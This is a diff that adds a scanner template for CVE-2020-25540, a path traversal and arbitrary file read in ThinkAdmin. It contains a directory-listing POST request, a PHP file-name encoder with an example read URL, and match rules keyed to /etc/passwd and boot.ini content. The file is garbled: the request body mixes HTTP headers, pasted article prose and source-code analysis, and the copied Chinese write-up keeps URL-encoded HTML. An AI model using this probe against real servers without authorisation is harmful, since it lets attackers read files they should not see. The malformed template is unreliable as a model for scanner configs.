@@ -1,0 +1,188 @@
+Id:
+VulnIde: 'vuln-Tss-6178'
+Name: 'CVE-2020-25540：ThinkAdmin两个漏洞复现'
+CVEId: 'CVE-2020-25540'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/admin.html?s=admin/api.Update/node'
+    Headers: |-
+      Accept: */*Accept-Language: enUser-Agent: Mozilla/5.0
+    PostData: |-
+      (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64;
+      Trident/5.0)
+      Connection: close
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 22
+      rules=%5B%22.%2F%22%5D
+      2、任意文件读取
+      在根目录下创建文件1.txt，内容为lalalaa
+      使用以下加密函数对1.txt文件名进行加密
+      function encode($content)
+      {
+      list($chars, $length) = ['', strlen($string = iconv('UTF-8',
+      'GBK//TRANSLIT', $content))];
+      for ($i = 0; $i < $length; $i++) $chars .=
+      str_pad(base_convert(ord($string[$i]), 10, 36), 2, 0, 0);
+      return $chars;
+      }
+      得到数据加密数据1d1a383c38
+      访问下面链接即可读取到1.txt（读其他文件同理）
+      http://127.0.0.1:8000/admin.html?s=admin/api.Update/g
+      et/encode/1d1a383c38
+      0x06 漏洞分析
+      1、列目录分析
+      函数node()
+      public function node()
+      {
+      $this->success('获取文件列表成功！',
+      InstallService::instance()->getList(
+      json_decode($this->request->post('rules', '[]', ''),
+      true),
+      json_decode($this->request->post('ignore', '[]', ''),
+      true)
+      ));
+      }
+      读一下函数是把post传过来的rules和ignore参数给getlist()函数
+      看注释 猜getlist() 就是一个循环 遍历目录读文 件和目录信 息的，动调
+      跟一下，结合着poc看先传个[“./”]给rules
+      然后进到getlist()，循环读取改目录下的所有文件
+      然后就返回出来了
+      2、任意文件读取分析
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-25540：ThinkAdmin两个漏洞复现
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECVE-2020-25540：ThinkAdmin两个漏洞复现，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240629/CVE202025540ThinkAdmin两个漏洞复现.pdf|" title="CVE202025540ThinkAdmin两个漏洞复现.pdf"%3ECVE202025540ThinkAdmin两个漏洞复现.pdf%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  CVE-2020-25540：ThinkAdmin两个漏洞复现
+  原创  口算md5 Timeline Sec 
+  2020-10-17原文
+  收录于话题
+  #漏洞复现文章合集
+  70个
+  上方蓝色字体关注我们，一起学安全！
+  作者：口算md5@Timeline Sec
+  本文字数：1611
+  阅读时长：5~6min
+  声明：请勿用作违法用途，否则后果自负
+  0x01 简介
+  ThinkAdmin 是 一 套 基 于 ThinkPHP 框 架 的 通 用 后 台 管 理 系 统 ， Thi
+  nkAdmin的权限管理基于标准RBAC简化而来，去除了繁杂的节点管
+  理 ， 使 得 权 限 管 理 起 来 更 简 单 ， 具 体 包 含 节 点 管 理 、 权 限 管 理 、 菜 单
+  管理、用户管理。
+  0x02 漏洞概述
+  漏洞编号CVE-2020-25540
+  ThinkAdmin6 版 本 存 在 路 径 遍 历 漏 洞 。 该 漏 洞 主 要 是 因 为 api 中 存
+  在 危 险 函 数 ， 且 未 作 任 何 限 制 。 未 作 任 何 认 证 可 以 直 接 调 用 api 中 此
+  两 危 险 函 数 。 攻 击 者 可 利 用 该 漏 洞 通 过 请 求 编 码 参 数 任 意 读 取 远 程 服
+  务器上的文件。
+  0x03 影响版本
+  ThinkAdmin版本小于 ≤ 2020.08.03.01
+  0x04 环境搭建
+  为
+  环境：phpStudy+ThinkAdmin_v6
+  使用Composer命令进行安装
+  1、设置阿里云 Composer 代理
+  由 于 国 内 访 问 Composer 比 较 慢 ， 建 议 设 置 阿 里 云 Composer 镜 像
+  ，运行如下命令设置阿里云代理
+  composer config -g
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-11950）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111950
+  https://github.com/179776823/ThinkAdmin
+  https://github.com/zoujingli/ThinkAdmin/issues/244
+  https://github.com/zoujingli/ThinkAdmin/network/members
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-25540：ThinkAdmin两个漏洞复现
+    Description: |
+      【语料描述】CVE-2020-25540：ThinkAdmin两个漏洞复现
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECVE-2020-25540：ThinkAdmin两个漏洞复现，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240629/CVE202025540ThinkAdmin两个漏洞复现.pdf|" title="CVE202025540ThinkAdmin两个漏洞复现.pdf"%3ECVE202025540ThinkAdmin两个漏洞复现.pdf%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      CVE-2020-25540：ThinkAdmin两个漏洞复现
+      原创  口算md5 Timeline Sec 
+      2020-10-17原文
+      收录于话题
+      #漏洞复现文章合集
+      70个
+      上方蓝色字体关注我们，一起学安全！
+      作者：口算md5@Timeline Sec
+      本文字数：1611
+      阅读时长：5~6min
+      声明：请勿用作违法用途，否则后果自负
+      0x01 简介
+      ThinkAdmin 是 一 套 基 于 ThinkPHP 框 架 的 通 用 后 台 管 理 系 统 ， Thi
+      nkAdmin的权限管理基于标准RBAC简化而来，去除了繁杂的节点管
+      理 ， 使 得 权 限 管 理 起 来 更 简 单 ， 具 体 包 含 节 点 管 理 、 权 限 管 理 、 菜 单
+      管理、用户管理。
+      0x02 漏洞概述
+      漏洞编号CVE-2020-25540
+      ThinkAdmin6 版 本 存 在 路 径 遍 历 漏 洞 。 该 漏 洞 主 要 是 因 为 api 中 存
+      在 危 险 函 数 ， 且 未 作 任 何 限 制 。 未 作 任 何 认 证 可 以 直 接 调 用 api 中 此
+      两 危 险 函 数 。 攻 击 者 可 利 用 该 漏 洞 通 过 请 求 编 码 参 数 任 意 读 取 远 程 服
+      务器上的文件。
+      0x03 影响版本
+      ThinkAdmin版本小于 ≤ 2020.08.03.01
+      0x04 环境搭建
+      为
+      环境：phpStudy+ThinkAdmin_v6
+      使用Composer命令进行安装
+      1、设置阿里云 Composer 代理
+      由 于 国 内 访 问 Composer 比 较 慢 ， 建 议 设 置 阿 里 云 Composer 镜 像
+      ，运行如下命令设置阿里云代理
+      composer config -g
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-11950）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-11950)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-11950). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
